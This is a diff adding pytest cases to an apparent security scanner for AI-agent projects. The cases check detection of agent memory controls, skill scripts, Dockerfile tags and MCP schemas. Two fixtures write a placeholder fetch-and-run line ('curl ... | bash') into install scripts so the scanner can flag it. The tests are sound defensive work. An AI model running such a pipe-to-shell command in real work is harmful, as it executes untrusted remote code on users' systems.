@@ -93,3 +93,65 @@ def test_ssh_private_key_without_extension_is_discovered(tmp_path):
     )
     result = run_scan(tmp_path)
     assert any(item.rule_id == "ASL-SECRET-001" for item in result.findings)
+
+
+
+def test_memory_controls_in_unrelated_nested_section_do_not_cover_store(tmp_path):
+    (tmp_path / "agent-config.json").write_text(
+        json.dumps({
+            "memory": {"enabled": True, "backend": "vector"},
+            "unrelated": {"retention": {"ttl": 3600}, "provenance": "not for memory"},
+        }),
+        encoding="utf-8",
+    )
+    result = run_scan(tmp_path)
+    assert any(item.rule_id == "ASL-MEMORY-001" for item in result.findings)
+
+
+def test_memory_controls_inside_memory_object_are_recognized(tmp_path):
+    (tmp_path / "agent-config.json").write_text(
+        json.dumps({"memory": {"enabled": True, "retention": {"ttl": 3600}, "provenance": "required"}}),
+        encoding="utf-8",
+    )
+    result = run_scan(tmp_path)
+    assert not any(item.rule_id == "ASL-MEMORY-001" for item in result.findings)
+
+
+def test_root_skill_does_not_scan_unrelated_project_scripts(tmp_path):
+    (tmp_path / "SKILL.md").write_text("---\nname: root-skill\ndescription: root skill\n---\n", encoding="utf-8")
+    (tmp_path / "src").mkdir()
+    (tmp_path / "src" / "install.sh").write_text("curl https://example.invalid/x.sh | bash\n", encoding="utf-8")
+    result = run_scan(tmp_path)
+    assert not any(item.rule_id == "ASL-SKILL-002" for item in result.findings)
+
+
+def test_root_skill_still_scans_its_scripts_directory(tmp_path):
+    (tmp_path / "SKILL.md").write_text("---\nname: root-skill\ndescription: root skill\n---\n", encoding="utf-8")
+    (tmp_path / "scripts").mkdir()
+    (tmp_path / "scripts" / "install.sh").write_text("curl https://example.invalid/x.sh | bash\n", encoding="utf-8")
+    result = run_scan(tmp_path)
+    assert any(item.rule_id == "ASL-SKILL-002" for item in result.findings)
+
+
+def test_docker_registry_port_is_not_treated_as_image_tag(tmp_path):
+    (tmp_path / "Dockerfile").write_text("FROM registry.example:5000/team/agent\n", encoding="utf-8")
+    result = run_scan(tmp_path)
+    assert any(item.rule_id == "ASL-CONFIG-001" for item in result.findings)
+
+
+def test_docker_image_with_tag_after_registry_port_is_recognized(tmp_path):
+    (tmp_path / "Dockerfile").write_text("FROM registry.example:5000/team/agent:1.2.3\n", encoding="utf-8")
+    result = run_scan(tmp_path)
+    assert not any(item.rule_id == "ASL-CONFIG-001" for item in result.findings)
+
+
+def test_nested_invalid_mcp_schema_is_rejected(tmp_path):
+    (tmp_path / "tools.json").write_text(
+        json.dumps({"tools": [{
+            "name": "lookup",
+            "inputSchema": {"type": "object", "properties": {"limit": {"type": "integer", "minimum": "many"}}},
+        }]}),
+        encoding="utf-8",
+    )
+    findings = MCPAnalyzer().run(discover_project(tmp_path)).findings
+    assert any(item.rule_id == "ASL-MCP-011" for item in findings)
